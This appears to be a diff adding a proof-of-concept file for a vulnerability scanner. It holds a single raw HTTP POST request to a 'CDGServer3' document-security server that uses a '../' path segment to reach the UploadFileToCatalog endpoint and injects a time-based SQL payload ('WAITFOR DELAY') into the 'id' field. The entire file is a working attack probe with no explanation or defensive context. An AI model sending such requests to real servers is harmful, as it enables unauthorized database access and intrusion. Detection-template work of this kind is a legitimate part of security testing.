@@ -1,0 +1,5 @@
+POST /CDGServer3/js/../policy/UploadFileToCatalog?fromurl=../user/dataSearch.jsp HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+ 
+id=1';WAITFOR DELAY '0:0:3'--
